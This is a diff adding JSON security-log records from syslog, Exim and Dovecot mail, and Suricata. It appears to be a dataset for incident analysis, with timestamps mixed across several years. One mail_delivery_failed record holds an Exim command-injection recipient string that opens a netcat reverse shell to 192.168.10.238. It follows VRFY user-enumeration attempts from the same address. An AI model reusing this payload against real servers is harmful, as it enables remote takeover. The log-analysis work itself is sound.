+        "id": "0e583e9acddc",
+        "timestamp": "2026-04-30T01:37:35",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_failed",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "deka-monitoring-agent.service",
+            "result": "exit-code",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "4f2478f0f16c",
+        "timestamp": "2026-04-30T01:37:35",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_restart_scheduled",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "deka-agent.service",
+            "restart_count": 1,
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "97c73ee73dc0",
+        "timestamp": "2026-04-30T01:37:36",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_restart_scheduled",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "deka-monitoring-agent.service",
+            "restart_count": 1,
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "79701cb81e15",
+        "timestamp": "2026-04-30T01:50:07",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_process_exited",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "lscpd.service",
+            "code": "exited",
+            "status": "255/EXCEPTION",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "81858493b99e",
+        "timestamp": "2026-04-30T01:50:07",
+        "log_source": "syslog",
+        "host": "localhost",
+        "event_type": "service_failed",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "name": "lscpd.service",
+            "result": "exit-code",
+            "process": "systemd"
+        }
+    },
+    {
+        "id": "26dfcfb98ce8",
+        "timestamp": "2020-02-29T00:03:40",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_received",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "sender": "kelsey@mail.cup.com",
+            "message_id": "1j7pbY-0008Ht-Oi",
+            "tags": {
+                "U": "www-data",
+                "P": "local",
+                "S": "2324",
+                "id": "20200229000340.Horde.GZ48cGJO82V79Bod2zWze3R@mail.cup.com"
+            }
+        }
+    },
+    {
+        "id": "3f9b13dc29f0",
+        "timestamp": "2020-02-29T00:03:40",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_delivered",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "recipient": "latrice",
+            "recipient_address": "latrice@mail.cup.com",
+            "message_id": "1j7pbY-0008Ht-Oi",
+            "tags": {
+                "R": "local_user",
+                "T": "mail_spool"
+            }
+        }
+    },
+    {
+        "id": "d7bfff3cfbd7",
+        "timestamp": "2020-02-29T00:03:40",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_delivered",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "recipient": "maile",
+            "recipient_address": "maile@mail.cup.com",
+            "message_id": "1j7pbY-0008Ht-Oi",
+            "tags": {
+                "R": "local_user",
+                "T": "mail_spool"
+            }
+        }
+    },
+    {
+        "id": "2dabe5319b5c",
+        "timestamp": "2020-02-29T00:03:40",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_completed",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "message_id": "1j7pbY-0008Ht-Oi"
+        }
+    },
+    {
+        "id": "605d33609e78",
+        "timestamp": "2020-02-29T00:04:23",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_received",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "sender": "karri@mail.cup.com",
+            "message_id": "1j7pcF-0008Ic-AW",
+            "tags": {
+                "U": "www-data",
+                "P": "local",
+                "S": "1370",
+                "id": "20200229000423.Horde.zTR6H5WsDEhVuP5_htB0eUC@mail.cup.com"
+            }
+        }
+    },
+    {
+        "id": "89b124cf6400",
+        "timestamp": "2020-02-29T00:04:23",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_delivered",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "recipient": "georgie",
+            "recipient_address": "georgie@mail.cup.com",
+            "message_id": "1j7pcF-0008Ic-AW",
+            "tags": {
+                "R": "local_user",
+                "T": "mail_spool"
+            }
+        }
+    },
+    {
+        "id": "3b0e392b0831",
+        "timestamp": "2020-02-29T00:04:23",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_completed",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "message_id": "1j7pcF-0008Ic-AW"
+        }
+    },
+    {
+        "id": "d334d8e01ba5",
+        "timestamp": "2020-02-29T00:04:25",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_queue_run",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "phase": "Start",
+            "pid": 31912
+        }
+    },
+    {
+        "id": "0837eb619f92",
+        "timestamp": "2020-02-29T00:04:25",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_queue_run",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "phase": "End",
+            "pid": 31912
+        }
+    },
+    {
+        "id": "9bd5ba29f321",
+        "timestamp": "2020-02-29T00:05:31",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_received",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "sender": "karri@mail.cup.com",
+            "message_id": "1j7pdL-0008J0-Ph",
+            "tags": {
+                "U": "www-data",
+                "P": "local",
+                "S": "1098",
+                "id": "20200229000531.Horde.QgHry8gUHCHu_A6dJkCayVd@mail.cup.com"
+            }
+        }
+    },
+    {
+        "id": "50f3930c23ca",
+        "timestamp": "2020-02-29T00:05:32",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_delivered",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "recipient": "bertie",
+            "recipient_address": "bertie@mail.cup.com",
+            "message_id": "1j7pdL-0008J0-Ph",
+            "tags": {
+                "R": "local_user",
+                "T": "mail_spool"
+            }
+        }
+    },
+    {
+        "id": "f6380a140d05",
+        "timestamp": "2020-02-29T00:05:32",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_delivered",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "recipient": "kelsey",
+            "recipient_address": "kelsey@mail.cup.com",
+            "message_id": "1j7pdL-0008J0-Ph",
+            "tags": {
+                "R": "local_user",
+                "T": "mail_spool"
+            }
+        }
+    },
+    {
+        "id": "76793b9d4a64",
+        "timestamp": "2020-02-29T00:05:32",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_completed",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "message_id": "1j7pdL-0008J0-Ph"
+        }
+    },
+    {
+        "id": "7d38351f77c3",
+        "timestamp": "2020-02-29T00:05:54",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_received",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "sender": "della@mail.cup.com",
+            "message_id": "1j7pdi-0008JH-Up",
+            "tags": {
+                "U": "www-data",
+                "P": "local",
+                "S": "1362",
+                "id": "20200229000554.Horde.aWcJpV6Hqlt-_-PPEEqqf4C@mail.cup.com"
+            }
+        }
+    },
+    {
+        "id": "4214373d3e07",
+        "timestamp": "2020-02-29T00:05:55",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_delivered",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "recipient": "irwin",
+            "recipient_address": "irwin@mail.cup.com",
+            "message_id": "1j7pdi-0008JH-Up",
+            "tags": {
+                "R": "local_user",
+                "T": "mail_spool"
+            }
+        }
+    },
+    {
+        "id": "0439c99d5c26",
+        "timestamp": "2020-02-29T00:05:55",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_completed",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "message_id": "1j7pdi-0008JH-Up"
+        }
+    },
+    {
+        "id": "3a29a55beb07",
+        "timestamp": "2020-02-29T00:10:01",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_received",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "sender": "della@mail.cup.com",
+            "message_id": "1j7phh-0008LZ-6q",
+            "tags": {
+                "U": "www-data",
+                "P": "local",
+                "S": "6269",
+                "id": "20200229001000.Horde.WV1xjZxgAZsuMh8KFDptL2k@mail.cup.com"
+            }
+        }
+    },
+    {
+        "id": "1ed907db7ec0",
+        "timestamp": "2020-02-29T00:10:01",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_completed",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "message_id": "1j7phh-0008LZ-6q"
+        }
+    },
+    {
+        "id": "1c50956ab75c",
+        "timestamp": "2020-02-29T00:11:25",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_received",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "sender": "kelsey@mail.cup.com",
+            "message_id": "1j7pj3-0008MH-Ft",
+            "tags": {
+                "U": "www-data",
+                "P": "local",
+                "S": "1215",
+                "id": "20200229001125.Horde.M-oOnyrz8bG9M_ff49U_IXl@mail.cup.com"
+            }
+        }
+    },
+    {
+        "id": "17cff232d09f",
+        "timestamp": "2020-02-29T00:11:25",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_completed",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "message_id": "1j7pj3-0008MH-Ft"
+        }
+    },
+    {
+        "id": "21916a8427ea",
+        "timestamp": "2020-02-29T00:34:25",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_queue_run",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "phase": "Start",
+            "pid": 32425
+        }
+    },
+    {
+        "id": "314a611f6c28",
+        "timestamp": "2020-02-29T00:34:25",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_queue_run",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "phase": "End",
+            "pid": 32425
+        }
+    },
+    {
+        "id": "7fbdf5489d58",
+        "timestamp": "2020-02-29T01:04:25",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_queue_run",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "phase": "Start",
+            "pid": 32589
+        }
+    },
+    {
+        "id": "2d5dc475f141",
+        "timestamp": "2020-02-29T01:04:25",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_queue_run",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "phase": "End",
+            "pid": 32589
+        }
+    },
+    {
+        "id": "9c5485cd150e",
+        "timestamp": "2020-03-04T19:17:34",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_no_reverse_dns",
+        "severity": null,
+        "username": null,
+        "source_ip": "192.168.10.238",
+        "details": {}
+    },
+    {
+        "id": "db579c0b5d7f",
+        "timestamp": "2020-03-04T19:21:48",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_no_reverse_dns",
+        "severity": null,
+        "username": null,
+        "source_ip": "192.168.10.238",
+        "details": {}
+    },
+    {
+        "id": "8fdcabefe7dd",
+        "timestamp": "2020-03-04T19:21:48",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_no_reverse_dns",
+        "severity": null,
+        "username": null,
+        "source_ip": "192.168.10.238",
+        "details": {}
+    },
+    {
+        "id": "05f1ed1c3106",
+        "timestamp": "2020-03-04T19:21:48",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_no_reverse_dns",
+        "severity": null,
+        "username": null,
+        "source_ip": "192.168.10.238",
+        "details": {}
+    },
+    {
+        "id": "e71976ecc765",
+        "timestamp": "2020-03-04T19:21:48",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_no_reverse_dns",
+        "severity": null,
+        "username": null,
+        "source_ip": "192.168.10.238",
+        "details": {}
+    },
+    {
+        "id": "da4c968ebf7f",
+        "timestamp": "2020-03-04T19:21:48",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_no_reverse_dns",
+        "severity": null,
+        "username": null,
+        "source_ip": "192.168.10.238",
+        "details": {}
+    },
+    {
+        "id": "a85c4901fd17",
+        "timestamp": "2020-03-04T19:21:48",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "service_user_unknown",
+        "severity": null,
+        "username": "boyce",
+        "source_ip": "192.168.10.238",
+        "details": {
+            "verb": "VRFY",
+            "address": "boyce@cup.com",
+            "tags": {
+                "H": "(x)"
+            }
+        }
+    },
+    {
+        "id": "613c441453e1",
+        "timestamp": "2020-03-04T19:21:48",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "service_user_unknown",
+        "severity": null,
+        "username": "terina",
+        "source_ip": "192.168.10.238",
+        "details": {
+            "verb": "VRFY",
+            "address": "terina@cup.com",
+            "tags": {
+                "H": "(x)"
+            }
+        }
+    },
+    {
+        "id": "cba6674181f9",
+        "timestamp": "2020-03-04T19:21:48",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "service_user_unknown",
+        "severity": null,
+        "username": "casey",
+        "source_ip": "192.168.10.238",
+        "details": {
+            "verb": "VRFY",
+            "address": "casey@cup.com",
+            "tags": {
+                "H": "(x)"
+            }
+        }
+    },
+    {
+        "id": "ff816d327bcf",
+        "timestamp": "2020-03-04T19:21:48",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "service_user_unknown",
+        "severity": null,
+        "username": "lida",
+        "source_ip": "192.168.10.238",
+        "details": {
+            "verb": "VRFY",
+            "address": "lida@cup.com",
+            "tags": {
+                "H": "(x)"
+            }
+        }
+    },
+    {
+        "id": "fa62f530c53e",
+        "timestamp": "2020-03-04T19:21:48",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "service_user_unknown",
+        "severity": null,
+        "username": "nereida",
+        "source_ip": "192.168.10.238",
+        "details": {
+            "verb": "VRFY",
+            "address": "nereida@cup.com",
+            "tags": {
+                "H": "(x)"
+            }
+        }
+    },
+    {
+        "id": "bcf0eea5652a",
+        "timestamp": "2020-03-04T19:21:48",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "service_user_unknown",
+        "severity": null,
+        "username": "gabriella",
+        "source_ip": "192.168.10.238",
+        "details": {
+            "verb": "VRFY",
+            "address": "gabriella@cup.com",
+            "tags": {
+                "H": "(x)"
+            }
+        }
+    },
+    {
+        "id": "6c7bdbfc3fff",
+        "timestamp": "2020-03-04T19:36:19",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_delivery_failed",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "recipient": "${run{\\x2fbin\\x2fsh\\t-c\\t\\x22nc\\t-e\\t\\x2fbin\\x2fsh\\t192.168.10.238\\t9963\\x22}}@localhost",
+            "reason": "Too many \"Received\" headers - suspected mail loop",
+            "message_id": "1j9ZoZ-0002Jk-9W"
+        }
+    },
+    {
+        "id": "f834d090f64e",
+        "timestamp": "2020-03-04T19:38:19",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_frozen",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "message_id": "1j9ZoZ-0002Jk-9W"
+        }
+    },
+    {
+        "id": "dfc5dde5eb7a",
+        "timestamp": "2020-03-04T20:04:25",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_frozen",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "message_id": "1j9ZoZ-0002Jk-9W"
+        }
+    },
+    {
+        "id": "bab8429ba09c",
+        "timestamp": "2020-03-04T20:34:25",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_frozen",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "message_id": "1j9ZoZ-0002Jk-9W"
+        }
+    },
+    {
+        "id": "29a3941d857e",
+        "timestamp": "2020-03-04T21:04:25",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_frozen",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "message_id": "1j9ZoZ-0002Jk-9W"
+        }
+    },
+    {
+        "id": "bc83f1eddc20",
+        "timestamp": "2020-03-04T21:34:25",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_frozen",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "message_id": "1j9ZoZ-0002Jk-9W"
+        }
+    },
+    {
+        "id": "18f1997767ec",
+        "timestamp": "2020-03-04T22:04:25",
+        "log_source": "mail",
+        "host": null,
+        "event_type": "mail_frozen",
+        "severity": null,
+        "username": null,
+        "source_ip": null,
+        "details": {
+            "message_id": "1j9ZoZ-0002Jk-9W"
+        }
+    },
+    {
+        "id": "28691d5bb252",
+        "timestamp": "2024-02-29T00:00:12",
+        "log_source": "mail",
+        "host": "mail-0",
+        "event_type": "mail_login",
+        "severity": null,
+        "username": "karri",
+        "source_ip": "127.0.0.1",
+        "details": {
+            "service": "imap",
+            "auth_method": "PLAIN"
+        }
+    },
+    {
+        "id": "ebc29655c5d3",
+        "timestamp": "2024-02-29T00:00:12",
+        "log_source": "mail",
+        "host": "mail-0",
+        "event_type": "mail_logout",
+        "severity": null,
+        "username": "karri",
+        "source_ip": null,
+        "details": {
+            "bytes_in": 26,
+            "bytes_out": 471
+        }
+    },
+    {
+        "id": "b2b483a0cbf6",
+        "timestamp": "2024-02-29T00:00:14",
+        "log_source": "mail",
+        "host": "mail-0",
+        "event_type": "mail_login",
+        "severity": null,
+        "username": "karri",
+        "source_ip": "127.0.0.1",
+        "details": {
+            "service": "imap",
+            "auth_method": "PLAIN"
+        }
+    },
+    {
+        "id": "28ceccdf7c62",
+        "timestamp": "2024-02-29T00:00:14",
+        "log_source": "mail",
+        "host": "mail-0",
+        "event_type": "mail_error",
+        "severity": null,
+        "username": "karri",
+        "source_ip": null,
+        "details": {
+            "reason": "file_dotlock_create(/var/mail/karri) failed: Permission denied (euid=1008(karri) egid=1008(karri) missing +w perm: /var/mail, we're not in group 8(mail), dir owned by 0:8 mode=0775) (set mail_privileged_group=mail)"
+        }
+    },
+    {
+        "id": "902ce899305b",
+        "timestamp": "2024-02-29T00:00:14",
+        "log_source": "mail",
+        "host": "mail-0",
+        "event_type": "mail_logout",
+        "severity": null,
+        "username": "karri",
+        "source_ip": null,
+        "details": {
+            "bytes_in": 177,
+            "bytes_out": 1115
+        }
+    },
+    {
+        "id": "92f7b467997d",
+        "timestamp": "2024-02-29T00:00:23",
+        "log_source": "mail",
+        "host": "mail-0",
+        "event_type": "mail_login",
+        "severity": null,
+        "username": "kelsey",
+        "source_ip": "127.0.0.1",
+        "details": {
+            "service": "imap",
+            "auth_method": "PLAIN"
+        }
+    },
+    {
+        "id": "d7698a08692e",
+        "timestamp": "2024-02-29T00:00:23",
+        "log_source": "mail",
+        "host": "mail-0",
+        "event_type": "mail_error",
+        "severity": null,
+        "username": "kelsey",
+        "source_ip": null,
+        "details": {
+            "reason": "file_dotlock_create(/var/mail/kelsey) failed: Permission denied (euid=1005(kelsey) egid=1005(kelsey) missing +w perm: /var/mail, we're not in group 8(mail), dir owned by 0:8 mode=0775) (set mail_privileged_group=mail)"
+        }
+    },
+    {
+        "id": "8a75b9bd51b6",
+        "timestamp": "2024-02-29T00:00:23",
+        "log_source": "mail",
+        "host": "mail-0",
+        "event_type": "mail_logout",
+        "severity": null,
+        "username": "kelsey",
+        "source_ip": null,
+        "details": {
+            "bytes_in": 79,
+            "bytes_out": 875
+        }
+    },
+    {
+        "id": "1454897a6e78",
+        "timestamp": "2024-02-29T00:00:31",
+        "log_source": "mail",
+        "host": "mail-0",
+        "event_type": "mail_login",
+        "severity": null,
+        "username": "della",
+        "source_ip": "127.0.0.1",
+        "details": {
+            "service": "imap",
+            "auth_method": "PLAIN"
+        }
+    },
+    {
+        "id": "18c4ea0d9314",
+        "timestamp": "2024-02-29T00:00:31",
+        "log_source": "mail",
+        "host": "mail-0",
+        "event_type": "mail_error",
+        "severity": null,
+        "username": "della",
+        "source_ip": null,
+        "details": {
+            "reason": "file_dotlock_create(/var/mail/della) failed: Permission denied (euid=1013(della) egid=1013(della) missing +w perm: /var/mail, we're not in group 8(mail), dir owned by 0:8 mode=0775) (set mail_privileged_group=mail)"
+        }
+    },
+    {
+        "id": "a02ca021fc07",
+        "timestamp": "2024-02-29T00:00:31",
+        "log_source": "mail",
+        "host": "mail-0",
+        "event_type": "mail_logout",
+        "severity": null,
+        "username": "della",
+        "source_ip": null,
+        "details": {
+            "bytes_in": 79,
+            "bytes_out": 873
+        }
+    },
+    {
+        "id": "a117b861999b",
+        "timestamp": "2024-02-29T00:00:44",
+        "log_source": "mail",
+        "host": "mail-0",
+        "event_type": "mail_error",
+        "severity": null,
+        "username": "portia",
+        "source_ip": null,
+        "details": {
+            "reason": "file_dotlock_create(/var/mail/portia) failed: Permission denied (euid=1004(portia) egid=1004(portia) missing +w perm: /var/mail, we're not in group 8(mail), dir owned by 0:8 mode=0775) (set mail_privileged_group=mail)"
+        }
+    },
+    {
+        "id": "8a90733424ec",
+        "timestamp": "2024-02-29T07:22:12",
+        "log_source": "mail",
+        "host": "mail-0",
+        "event_type": "service_auth_failure",
+        "severity": null,
+        "username": "sunni",
+        "source_ip": "127.0.0.1",
+        "details": {
+            "service": "imap",
+            "attempts": 2,
+            "seconds": 12,
+            "auth_method": "PLAIN"
+        }
+    },
+    {
+        "id": "ea52bcd10134",
+        "timestamp": "2024-02-29T08:25:28",
+        "log_source": "mail",
+        "host": "mail-0",
+        "event_type": "service_auth_failure",
+        "severity": null,
+        "username": "maile",
+        "source_ip": "127.0.0.1",
+        "details": {
+            "service": "imap",
+            "attempts": 2,
+            "seconds": 12,
+            "auth_method": "PLAIN"
+        }
+    },
+    {
+        "id": "724a2c4754e5",
+        "timestamp": "2024-02-29T15:23:08",
+        "log_source": "mail",
+        "host": "mail-0",
+        "event_type": "service_auth_failure",
+        "severity": null,
+        "username": "danette",
+        "source_ip": "127.0.0.1",
+        "details": {
+            "service": "imap",
+            "attempts": 2,
+            "seconds": 13,
+            "auth_method": "PLAIN"
+        }
+    },
+    {
+        "id": "111340b1dfdc",
+        "timestamp": "2024-02-29T15:38:46",
+        "log_source": "mail",
+        "host": "mail-0",
+        "event_type": "service_auth_failure",
+        "severity": null,
+        "username": "daryl",
+        "source_ip": "127.0.0.1",
+        "details": {
+            "service": "imap",
+            "attempts": 2,
+            "seconds": 12,
+            "auth_method": "PLAIN"
+        }
+    },
+    {
+        "id": "02ee0ffa5952",
+        "timestamp": "2026-03-04T19:17:33",
+        "log_source": "mail",
+        "host": "mail",
+        "event_type": "mail_probe",
+        "severity": null,
+        "username": "",
+        "source_ip": "192.168.10.238",
+        "details": {
+            "service": "imap",
+            "seconds": 0
+        }
+    },
+    {
+        "id": "bbb8335eab1b",
+        "timestamp": "2020-02-29T00:00:13.674931+00:00",
+        "log_source": "suricata",
+        "host": null,
+        "event_type": "ids_alert",
+        "severity": "medium",
+        "username": null,
+        "source_ip": "192.168.10.190",
+        "details": {
+            "signature": "ET POLICY Http Client Body contains pass= in cleartext",
+            "signature_id": 2012887,
+            "category": "Potential Corporate Privacy Violation",
+            "action": "allowed",
+            "url": "/login.php",
+            "http_method": "POST",
+            "dest_ip": "192.168.10.154",
+            "dest_port": 80,
+            "proto": "TCP",
+            "flow_id": 149665274984610,
+            "suricata_severity": 1
+        }
+    },
+    {
+        "id": "6a8283e43ff2",
+        "timestamp": "2020-02-29T06:11:02.147044+00:00",
+        "log_source": "suricata",
+        "host": null,
+        "event_type": "ids_alert",
+        "severity": "medium",
+        "username": null,
+        "source_ip": "192.168.10.238",
+        "details": {
+            "signature": "ET POLICY Http Client Body contains pass= in cleartext",
+            "signature_id": 2012887,
+            "category": "Potential Corporate Privacy Violation",
+            "action": "allowed",
+            "url": "/login.php",
+            "http_method": "POST",
+            "dest_ip": "192.168.10.154",
+            "dest_port": 80,
+            "proto": "TCP",
+            "flow_id": 415686269975930,
+            "suricata_severity": 1
+        }
+    },
+    {
+        "id": "dd2c09705e17",
+        "timestamp": "2020-02-29T06:47:48.990684+00:00",
+        "log_source": "suricata",
+        "host": null,
+        "event_type": "ids_alert",
+        "severity": "medium",
+        "username": null,
+        "source_ip": "192.168.10.4",
+        "details": {
+            "signature": "ET POLICY Http Client Body contains pass= in cleartext",
+            "signature_id": 2012887,
+            "category": "Potential Corporate Privacy Violation",
+            "action": "allowed",
+            "url": "/login.php",
+            "http_method": "POST",
+            "dest_ip": "192.168.10.154",
+            "dest_port": 80,
+            "proto": "TCP",
+            "flow_id": 336611771683763,
+            "suricata_severity": 1
+        }
+    },
+    {
+        "id": "bc772ee567ea",
+        "timestamp": "2020-02-29T07:04:53.484158+00:00",
+        "log_source": "suricata",
+        "host": null,
+        "event_type": "ids_alert",
+        "severity": "medium",
+        "username": null,
+        "source_ip": "192.168.10.200",
+        "details": {
+            "signature": "ET POLICY Http Client Body contains pass= in cleartext",
+            "signature_id": 2012887,
+            "category": "Potential Corporate Privacy Violation",
+            "action": "allowed",
+            "url": "/login.php",
+            "http_method": "POST",
+            "dest_ip": "192.168.10.154",
+            "dest_port": 80,
+            "proto": "TCP",
+            "flow_id": 1822318335967487,
+            "suricata_severity": 1
+        }
+    },
+    {
+        "id": "3521148110ac",
+        "timestamp": "2020-02-29T07:15:03.642031+00:00",
+        "log_source": "suricata",
+        "host": null,
+        "event_type": "ids_alert",
+        "severity": "medium",
+        "username": null,
+        "source_ip": "192.168.10.238",
+        "details": {
+            "signature": "ET POLICY Http Client Body contains pass= in cleartext",
+            "signature_id": 2012887,
+            "category": "Potential Corporate Privacy Violation",
+            "action": "allowed",
+            "url": "/login.php",
+            "http_method": "POST",
+            "dest_ip": "192.168.10.154",
+            "dest_port": 80,
+            "proto": "TCP",
+            "flow_id": 2172830656995980,
+            "suricata_severity": 1
+        }
+    },
+    {
+        "id": "71d9f059c44d",
+        "timestamp": "2020-02-29T07:22:11.054966+00:00",
+        "log_source": "suricata",
+        "host": null,
+        "event_type": "ids_alert",
+        "severity": "medium",
+        "username": null,
+        "source_ip": "192.168.10.4",
+        "details": {
+            "signature": "ET POLICY Http Client Body contains pass= in cleartext",
+            "signature_id": 2012887,
+            "category": "Potential Corporate Privacy Violation",
+            "action": "allowed",
+            "url": "/login.php",
+            "http_method": "POST",
+            "dest_ip": "192.168.10.154",
+            "dest_port": 80,
+            "proto": "TCP",
+            "flow_id": 1853435441054604,
+            "suricata_severity": 1
+        }
+    },
+    {
+        "id": "39ffafa774d7",
+        "timestamp": "2020-02-29T07:22:27.980666+00:00",
+        "log_source": "suricata",
+        "host": null,
+        "event_type": "ids_alert",
+        "severity": "medium",
+        "username": null,
+        "source_ip": "192.168.10.190",
+        "details": {
+            "signature": "ET POLICY Http Client Body contains pass= in cleartext",
+            "signature_id": 2012887,
+            "category": "Potential Corporate Privacy Violation",
+            "action": "allowed",
+            "url": "/login.php",
+            "http_method": "POST",
+            "dest_ip": "192.168.10.154",
+            "dest_port": 80,
+            "proto": "TCP",
+            "flow_id": 448918860038765,
+            "suricata_severity": 1
+        }
+    },
+    {
+        "id": "08073f13b3f3",
+        "timestamp": "2020-02-29T07:23:05.542017+00:00",
+        "log_source": "suricata",
+        "host": null,
+        "event_type": "ids_alert",
+        "severity": "medium",
+        "username": null,
+        "source_ip": "192.168.10.4",
+        "details": {
+            "signature": "ET POLICY Http Client Body contains pass= in cleartext",
+            "signature_id": 2012887,
+            "category": "Potential Corporate Privacy Violation",
+            "action": "allowed",
+            "url": "/login.php",
+            "http_method": "POST",
+            "dest_ip": "192.168.10.154",
+            "dest_port": 80,
+            "proto": "TCP",
+            "flow_id": 1041630792117045,
+            "suricata_severity": 1
+        }
+    },
+    {
+        "id": "9cbab9c4ae79",
+        "timestamp": "2020-02-29T10:01:45.347401+00:00",
+        "log_source": "suricata",
+        "host": null,
+        "event_type": "tls_session",
+        "severity": "monitor",
+        "username": null,
+        "source_ip": "192.168.10.238",
+        "details": {
+            "subject": "CN=mail.cup.com",
+            "issuerdn": "CN=ChangeMe",
+            "sni": "mail.cup.com",
+            "version": "TLS 1.2",
+            "dest_ip": "192.168.10.154",
+            "dest_port": 443,
+            "proto": "TCP",
+            "flow_id": 1031853922926078
+        }
+    },
+    {
+        "id": "c5258d4255b5",
+        "timestamp": "2020-02-29T23:57:41.863862+00:00",
+        "log_source": "suricata",
+        "host": null,
+        "event_type": "tls_session",
+        "severity": "monitor",
+        "username": null,
+        "source_ip": "192.168.10.238",
+        "details": {
+            "subject": "CN=mail.cup.com",
+            "issuerdn": "CN=ChangeMe",
+            "sni": "mail.cup.com",
+            "version": "TLS 1.2",
+            "dest_ip": "192.168.10.154",
+            "dest_port": 443,
+            "proto": "TCP",
+            "flow_id": 706440422823011
+        }
+    },
+    {
+        "id": "44fa6cb08e88",
+        "timestamp": "2020-03-01T08:47:14.514845+00:00",
+        "log_source": "suricata",
+        "host": null,
+        "event_type": "tls_session",
+        "severity": "monitor",
+        "username": null,
+        "source_ip": "192.168.10.190",
+        "details": {
+            "subject": "CN=mail.cup.com",
+            "issuerdn": "CN=ChangeMe",
+            "sni": "mail.cup.com",
+            "version": "TLS 1.2",
+            "dest_ip": "192.168.10.154",
+            "dest_port": 443,
+            "proto": "TCP",
+            "flow_id": 1320186889288609
+        }
+    },
+    {
+        "id": "312c474b6ca7",
+        "timestamp": "2020-03-01T09:19:23.509647+00:00",
+        "log_source": "suricata",
+        "host": null,
+        "event_type": "tls_session",
+        "severity": "monitor",
+        "username": null,
+        "source_ip": "192.168.10.238",
+        "details": {
